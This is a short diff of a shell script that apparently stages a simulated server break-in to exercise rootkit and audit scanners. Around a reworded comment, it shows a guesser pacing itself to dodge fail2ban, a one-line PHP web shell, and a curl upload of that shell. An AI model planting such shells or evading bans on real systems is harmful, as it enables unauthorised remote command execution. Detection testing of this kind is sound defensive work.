@@ -55,8 +55,8 @@ sleep 2
 /fx/run-tools.sh e8-clean triage rkhunter chkrootkit lynis
 
 # The break-in. fail2ban bans after five failures in ten minutes, so this
-# guesser stops at five and waits out the window's worth in spirit: the jail
-# is told to forget it, which is what ten quiet minutes do.
+# guesser stops at five, and the jail is then told to forget it in place of
+# waiting ten minutes.
 as() { local src=$1; shift; curl -fsS --interface "$src" "$@"; }
 echo '<?php echo shell_exec($_REQUEST["c"]); ?>' > /root/avatar.php
 as 203.0.113.77 -o /dev/null -F "f=@/root/avatar.php" "http://$ME/upload.php"
